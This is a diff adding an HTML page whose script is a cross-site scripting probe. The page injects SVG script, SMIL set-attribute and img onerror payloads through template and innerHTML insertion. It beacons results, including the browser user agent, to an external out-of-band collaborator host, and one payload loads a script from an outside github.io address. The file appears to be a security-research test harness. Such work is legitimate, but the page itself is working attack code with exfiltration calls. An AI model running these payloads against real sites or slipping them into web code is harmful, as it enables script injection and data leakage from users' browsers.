@@ -1,0 +1,23 @@
+<!doctype html><meta charset="utf-8">
+<script>
+const O="https://lzo70e4jf0q1brhdnomecoz6rxxolk99.oastify.com";
+const B=m=>{(new Image()).src=O+"/?m="+encodeURIComponent(m)};
+B("UA "+navigator.userAgent);
+window.P=m=>B("FIRE "+m);
+addEventListener("DOMContentLoaded",()=>{
+  function T(html,id,mode){
+    try{
+      const t=document.createElement("template");t.innerHTML=html;
+      const d=document.createElement("div");d.id=id;document.body.appendChild(d);
+      if(mode==="inner")d.innerHTML=html;else d.replaceChildren(t.content);
+    }catch(e){B("ERR "+id+" "+e.message)}
+  }
+  T('<svg><script>P("inline-template")<\/script></svg>',"t1");
+  T('<svg><script href="//studienka.github.io/b.js"><\/script></svg>',"t2");
+  T('<svg><set attributeName=onload to="P(\'smil-onload\')"><\/svg>',"t3");
+  T('<svg><image href=x><set attributeName=onerror to="P(\'smil-onerror\')">',"t4");
+  T('<img src=x onerror="P(\'img-onerror\')">',"c1");
+  T('<svg><script>P("inline-inner")<\/script></svg>',"t5","inner");
+  setTimeout(()=>B("DONE"),3500);
+});
+</script>
